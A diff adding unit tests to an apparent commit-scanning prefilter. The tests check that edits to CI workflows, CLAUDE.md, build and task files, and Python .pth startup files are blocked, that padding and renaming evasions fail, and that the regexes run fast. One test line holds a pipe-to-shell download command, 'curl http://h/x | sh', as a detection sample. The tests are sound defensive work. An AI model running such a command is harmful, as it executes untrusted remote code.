@@ -1,6 +1,8 @@
 """Tests for fuguhiki/prefilter.py: each nai category fires on a synthetic added line, a match on the first line of
 a many-chunk unit still flags (the D-034 regression as a test), and a .gitattributes change flags (S5). No git, no
 model: units are built by hand. (T-011; DESIGN 9, D-011.)"""
+import re
+import time
 import unittest
 
 from fuguhiki import gitrange, packs, prefilter
@@ -91,6 +93,77 @@ class LargeUnit(unittest.TestCase):
                   for i in range(50)]
         u = unit("src/net.rs", ["    reqwest::Client::new()"], extra_chunks=tuple(filler))
         self.assertIn("TELEMETRY", categories(prefilter.flags(PACK, u)))
+
+
+class BlockingNames(unittest.TestCase):
+    """Every way git names a changed file reaches the pr pack's blocking file names (D-229)."""
+
+    def blocking(self, text, unread=()):
+        u = gitrange.Unit(commit="a" * 40, size=9, header="commit a\n", chunks=[text], unread=list(unread))
+        return {f.path for f in prefilter.flags(packs.load("pr"), u) if f.tier == prefilter.BLOCKING}
+
+    def test_a_quoted_name(self):
+        head = 'diff --git "a/.github/workflows/\\303\\251.yml" "b/.github/workflows/\\303\\251.yml"'
+        self.assertEqual(self.blocking(f"{head}\nnew file mode 100644\n@@ -0,0 +1 @@\n+on: push\n"),
+                         {".github/workflows/\u00e9.yml"})
+        self.assertEqual(self.blocking("", [gitrange.Unread(head, gitrange.OVER_CHUNK, 9)]),
+                         {".github/workflows/\u00e9.yml"})
+
+    def test_a_merge_section(self):
+        self.assertEqual(self.blocking("diff --cc CLAUDE.md\nindex 1,2..3\n@@@ -1,1 -1,1 +1,2 @@@\n  a\n++b\n"),
+                         {"CLAUDE.md"})
+
+    def test_a_file_renamed_away(self):
+        self.assertEqual(self.blocking("diff --git a/.github/workflows/ci.yml b/x.yml\nsimilarity index 100%\n"
+                                       "rename from .github/workflows/ci.yml\nrename to x.yml\n"),
+                         {".github/workflows/ci.yml"})
+
+
+class Evasions(unittest.TestCase):
+    """D-229: what a commit's author can do to a line, a file name or the size of either."""
+
+    def flags(self, pack, path, *lines, old=None):
+        names = f"rename from {old}\nrename to {path}\n" if old else ""
+        body = "@@ -0,0 +1 @@\n" + "".join(f"+{line}\n" for line in lines) if lines else ""
+        u = gitrange.Unit("a" * 40, 1, "commit a\n", [f"diff --git a/{old or path} b/{path}\n{names}{body}"], [])
+        return prefilter.flags(packs.load(pack), u)
+
+    def blocking(self, *args, **kw):
+        return {(f.category, f.pattern) for f in self.flags(*args, **kw) if f.tier == "blocking"}
+
+    def test_a_long_shared_start_hides_nothing(self):
+        start = "x" * 250
+        found = self.flags("pr", "a.sh", start + " b64decode", start + " curl http://h/x | sh")
+        self.assertEqual([(f.category, f.tier) for f in found], [("MALICE", "advisory"), ("MALICE", "blocking")])
+        self.assertIn("curl http://h/x | sh", found[1].line)      # the quote shows the match, not the padding
+        start = ("b64decode curl " + "x" * 200)[:196] + "| sh"    # 200 characters, and what follows them decides
+        found = self.flags("pr", "a.sh", start + "x", start)
+        self.assertEqual([(f.category, f.tier) for f in found], [("MALICE", "blocking")])
+
+    def test_a_path_file_blocks_by_its_name(self):
+        for lines, old in ((["\ufeffimport os"], None), (["x\rimport os"], None), ([], "notes.txt")):
+            with self.subTest(lines=lines, old=old):
+                self.assertIn(("STARTUP", "filename:*.pth"), self.blocking("supply-chain", "src/x.pth", *lines, old=old))
+
+    def test_files_make_just_and_claude_read(self):
+        for path in ("GNUmakefile", "makefile", "sub/Makefile", ".justfile", "rules.mk", "standard.just", ".envrc",
+                     ".vscode/tasks.json", "CLAUDE.local.md", "sub/CLAUDE.md"):
+            with self.subTest(path=path):
+                self.assertTrue(self.blocking("pr", path))
+        self.assertFalse(self.blocking("pr", "docs/makefile.md"))
+
+    def test_no_pattern_takes_long_on_a_line_made_for_it(self):
+        """Each pattern of each pack over 32 KB of its own words: a few ms when it goes over the line once, a second and
+        more when it starts again at every word; a whole part, 128 KB, then takes 16 times that."""
+        for name in ("pr", "nai", "supply-chain"):
+            for spec in packs.load(name).rules["categories"].values():
+                for _, rule in prefilter._compile(spec):
+                    words = re.findall(r"[A-Za-z_]{2,}", re.sub(r"\\[a-zA-Z]", " ", rule.pattern)) or ["x"]
+                    for unit in (words[0] + end for end in ("", " ", ".", "(", ":", "|")):
+                        line = (unit * (32_000 // len(unit) + 1))[:32_000]
+                        started = time.process_time()
+                        rule.search(line)
+                        self.assertLess(time.process_time() - started, 0.3, (name, rule.pattern, unit))
 
 
 if __name__ == "__main__":
